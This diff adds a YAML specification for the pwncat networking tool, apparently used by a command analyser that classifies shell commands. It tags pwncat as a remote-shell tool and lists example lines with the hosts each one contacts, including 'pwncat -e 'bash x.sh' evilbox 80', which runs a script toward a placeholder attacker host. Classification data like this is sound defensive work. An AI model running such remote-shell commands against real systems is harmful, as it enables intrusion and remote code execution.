@@ -1,0 +1,70 @@
+names: [pwncat, pwncat-cs, pwncat.py]
+syntax: gnu
+options:
+  "--exec": {kind: line, where: here, shell: sh}
+  "-e": {kind: line, where: here, shell: sh}
+  "--color": {kind: setting}
+  "--config": {kind: setting}
+  "--conn-robin": {kind: setting}
+  "--crlf": {kind: setting}
+  "--identity": {kind: setting}
+  "--info": {kind: setting}
+  "--local": {kind: setting}
+  "--ping-intvl": {kind: setting}
+  "--ping-robin": {kind: setting}
+  "--ping-word": {kind: setting}
+  "--platform": {kind: setting}
+  "--port": {kind: setting}
+  "--rebind-robin": {kind: setting}
+  "--rebind-wait": {kind: setting}
+  "--reconn-robin": {kind: setting}
+  "--reconn-wait": {kind: setting}
+  "--remote": {kind: host, forms: [bare]}
+  "--safe-word": {kind: setting}
+  "--script-recv": {kind: setting}
+  "--script-send": {kind: setting}
+  "--self-inject": {kind: setting}
+  "--source-addr": {kind: text}
+  "--source-port": {kind: setting}
+  "--tos": {kind: setting}
+  "--udp-sconnect-word": {kind: setting}
+  "-C": {kind: setting}
+  "-L": {kind: setting}
+  "-R": {kind: host, forms: [bare]}
+  "-T": {kind: setting}
+  "-c": {kind: setting}
+  "-i": {kind: setting}
+  "-m": {kind: setting}
+  "-p": {kind: setting}
+operands:
+  - {kind: host, forms: [bare], repeat: false}
+variants:
+  - names: ["-l", "--listen"]
+    operands:
+      - {kind: host, forms: [bare], repeat: false}
+    stdin: sent
+    classes: [remote-shell]
+stdin: sent
+classes:
+  - remote-shell
+examples:
+  - line: "pwncat --source-addr 203.0.113.5 192.0.2.10 4444"
+    contacts: ["192.0.2.10"]
+    mentions: ["203.0.113.5"]
+  - line: "pwncat-cs -m windows -lp 4444"
+    contacts: []
+    files: {}
+    runs: [pwncat-cs]
+    pane: remote
+  - line: "pwncat -e 'bash x.sh' evilbox 80"
+    contacts: [evilbox]
+    files: {shell: [x.sh]}
+    runs: [pwncat]
+    pane: changed
+  - line: "pwncat -R box01:4444 192.0.2.10 5555"
+    contacts: ["192.0.2.10", box01]
+  - line: "pwncat 192.0.2.10 4444"
+    contacts: ["192.0.2.10"]
+    files: {}
+    runs: [pwncat]
+    pane: remote
